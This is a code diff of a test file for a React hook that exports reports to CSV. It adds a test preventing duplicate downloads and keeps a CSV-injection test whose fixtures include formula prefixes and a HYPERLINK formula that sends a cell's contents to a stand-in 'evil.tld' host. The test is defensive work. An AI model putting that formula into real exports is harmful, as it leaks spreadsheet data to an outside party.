@@ -73,6 +73,27 @@ async function runExportAndReadRawCsv(
 }
 
 describe("useReportExport", () => {
+  test("starts only one download when requested twice before rendering", async () => {
+    const requestFn = vi.fn(async () => {
+      throw new Error("Offline");
+    });
+    const { result } = renderHook(
+      () => useReportExport({ filename: "cashflow", requestFn }),
+      { wrapper },
+    );
+    await act(async () => {
+      await Promise.all([
+        result.current.exportData(),
+        result.current.exportData(),
+      ]);
+    });
+    assert.equal(requestFn.mock.calls.length, 1);
+    await act(async () => {
+      await result.current.exportData();
+    });
+    assert.equal(requestFn.mock.calls.length, 2);
+  });
+
   test("neutralizes formula prefixes and preserves RFC 4180 quoting in row mode", async () => {
     const raw = await runExportAndReadRawCsv({
       columns: ["=Header", "Formula", "Hyperlink", "Gain", "Quoted"],
@@ -109,10 +130,7 @@ describe("useReportExport", () => {
       lines[1],
       '\'=1+1,\'+1+1,"\'=HYPERLINK(""https://evil.tld?x=""&A1,""Total"")",-123.45,"Acme, ""Inc."""',
     );
-    assert.equal(
-      lines[2],
-      '\'-1+1,\'@SUM(1+1),\'\t=1+1,-5,"\'\r=1+1"',
-    );
+    assert.equal(lines[2], "'-1+1,'@SUM(1+1),'\t=1+1,-5,\"'\r=1+1\"");
     // Third row contains embedded newlines inside quoted fields
     assert.equal(
       lines.slice(3).join("\n"),
